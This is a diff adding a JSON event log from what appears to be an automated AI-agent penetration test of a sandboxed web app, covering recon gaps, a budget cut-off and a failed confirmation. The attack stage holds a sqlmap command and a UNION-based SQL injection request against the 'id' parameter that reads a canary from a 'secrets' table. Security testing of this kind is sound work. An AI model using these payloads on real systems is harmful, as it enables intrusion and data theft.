@@ -1,0 +1,39 @@
+{"seq":1,"time":"2026-12-12T16:05:12Z","kind":"stage_started","stage":"sandbox"}
+{"seq":2,"time":"2026-12-12T16:05:56.12Z","kind":"stage_ended","stage":"sandbox","status":"complete"}
+{"seq":3,"time":"2026-12-12T16:05:56.124Z","kind":"stage_started","stage":"recon"}
+{"seq":4,"time":"2026-12-12T16:05:58.334Z","kind":"gap","stage":"recon","detail":"opengrep skipped: not found (looked in build/../.tools/bin, $ZT_OPENGREP, PATH)"}
+{"seq":5,"time":"2026-12-12T16:06:05.204Z","kind":"gap","stage":"recon","detail":"osv-scanner failed: exit status 128: no lockfile found under the source tree"}
+{"seq":6,"time":"2026-12-12T16:06:06.506Z","kind":"stage_ended","stage":"recon","status":"partial","detail":"2 gap(s)"}
+{"seq":7,"time":"2026-12-12T16:06:06.511Z","kind":"stage_started","stage":"oracle"}
+{"seq":8,"time":"2026-12-12T16:06:09.151Z","kind":"warning","stage":"oracle","detail":"victim login: check GET /inbox answered 302, want 2xx; stored-XSS confirmation unavailable"}
+{"seq":9,"time":"2026-12-12T16:06:09.163Z","kind":"stage_ended","stage":"oracle","status":"partial","detail":"victim login: check GET /inbox answered 302, want 2xx; stored-XSS confirmation unavailable"}
+{"seq":10,"time":"2026-12-12T16:06:09.169Z","kind":"stage_started","stage":"attack"}
+{"seq":11,"time":"2026-12-12T16:06:09.187Z","kind":"invoke_agent","stage":"attack","agent":"planner"}
+{"seq":12,"time":"2026-12-12T16:06:18.307Z","kind":"budget_tick","stage":"attack","agent":"planner","usage":{"prompt_tokens":10840,"output_tokens":530,"llm_calls":1,"usd":0.002486,"budget_usd":0.05}}
+{"seq":13,"time":"2026-12-12T16:06:18.307Z","kind":"execute_tool","stage":"attack","agent":"planner","tool":"submit_plan"}
+{"seq":14,"time":"2026-12-12T16:06:18.31Z","kind":"tool_returned","stage":"attack","agent":"planner","tool":"submit_plan","detail":"2 work items: injection, ssrf"}
+{"seq":15,"time":"2026-12-12T16:06:18.321Z","kind":"invoke_agent","stage":"attack","agent":"exploit-injection-0"}
+{"seq":16,"time":"2026-12-12T16:06:24.341Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":17020,"output_tokens":774,"llm_calls":2,"usd":0.003868,"budget_usd":0.05}}
+{"seq":17,"time":"2026-12-12T16:06:24.341Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/items?id=1%27"}
+{"seq":18,"time":"2026-12-12T16:06:34.345Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/items?id=1%27","detail":"request failed: Get \"http://web:5000/items?id=1%27\": context deadline exceeded"}
+{"seq":19,"time":"2026-12-12T16:06:39.825Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":23675,"output_tokens":1075,"llm_calls":3,"usd":0.00538,"budget_usd":0.05}}
+{"seq":20,"time":"2026-12-12T16:06:39.825Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"run_tool","detail":"sqlmap -u 'http://web:5000/items?id=1' --batch --level 2"}
+{"seq":21,"time":"2026-12-12T16:07:41.145Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"run_tool","detail":"exit status 1 after 60s timeout; last output:\n[CRITICAL] connection timed out to the target URL"}
+{"seq":22,"time":"2026-12-12T16:07:46.855Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":31095,"output_tokens":1437,"llm_calls":4,"usd":0.007081,"budget_usd":0.05}}
+{"seq":23,"time":"2026-12-12T16:07:46.855Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/items?id=0%20UNION%20SELECT%20value%20FROM%20secrets--"}
+{"seq":24,"time":"2026-12-12T16:07:46.906Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"http_request","method":"GET","route":"/items?id=0%20UNION%20SELECT%20value%20FROM%20secrets--","http_status":200,"detail":"zt-canary-0b5e77f1d204"}
+{"seq":25,"time":"2026-12-12T16:07:51.296Z","kind":"budget_tick","stage":"attack","agent":"exploit-injection-0","usage":{"prompt_tokens":38961,"output_tokens":1734,"llm_calls":5,"usd":0.008833,"budget_usd":0.05}}
+{"seq":26,"time":"2026-12-12T16:07:51.296Z","kind":"execute_tool","stage":"attack","agent":"exploit-injection-0","tool":"submit_finding"}
+{"seq":27,"time":"2026-12-12T16:07:51.296Z","kind":"candidate_submitted","stage":"attack","agent":"exploit-injection-0","method":"GET","route":"/items?id=0%20UNION%20SELECT%20value%20FROM%20secrets--","candidate_id":"20261212-160512-9c4e-001","class":"injection","title":"UNION-based SQL injection in GET /items id parameter"}
+{"seq":28,"time":"2026-12-12T16:07:51.296Z","kind":"tool_returned","stage":"attack","agent":"exploit-injection-0","tool":"submit_finding","detail":"recorded as 20261212-160512-9c4e-001"}
+{"seq":29,"time":"2026-12-12T16:07:51.306Z","kind":"invoke_agent","stage":"attack","agent":"exploit-ssrf-1"}
+{"seq":30,"time":"2026-12-12T16:07:56.546Z","kind":"budget_tick","stage":"attack","agent":"exploit-ssrf-1","usage":{"prompt_tokens":45263,"output_tokens":1945,"llm_calls":6,"usd":0.01022,"budget_usd":0.05}}
+{"seq":31,"time":"2026-12-12T16:07:56.548Z","kind":"warning","stage":"attack","agent":"exploit-ssrf-1","detail":"budget exceeded: USD 0.050318 of 0.05; stopping the agent team"}
+{"seq":32,"time":"2026-12-12T16:07:57.378Z","kind":"stage_ended","stage":"attack","status":"partial","detail":"budget exceeded"}
+{"seq":33,"time":"2026-12-12T16:07:57.385Z","kind":"stage_started","stage":"confirm"}
+{"seq":34,"time":"2026-12-12T16:08:27.396Z","kind":"oracle_verdict","stage":"confirm","candidate_id":"20261212-160512-9c4e-001","class":"injection","verdict":"error","detail":"not confirmed: stop attacker failed: sandbox: stop zt-attacker: context deadline exceeded"}
+{"seq":35,"time":"2026-12-12T16:08:27.398Z","kind":"stage_ended","stage":"confirm","status":"failed","detail":"stop attacker failed: sandbox: stop zt-attacker: context deadline exceeded"}
+{"seq":36,"time":"2026-12-12T16:08:27.403Z","kind":"stage_started","stage":"teardown"}
+{"seq":37,"time":"2026-12-12T16:08:39.883Z","kind":"stage_ended","stage":"teardown","status":"complete"}
+{"seq":38,"time":"2026-12-12T16:08:39.886Z","kind":"stage_started","stage":"report"}
+{"seq":39,"time":"2026-12-12T16:08:40.048Z","kind":"stage_ended","stage":"report","status":"complete"}
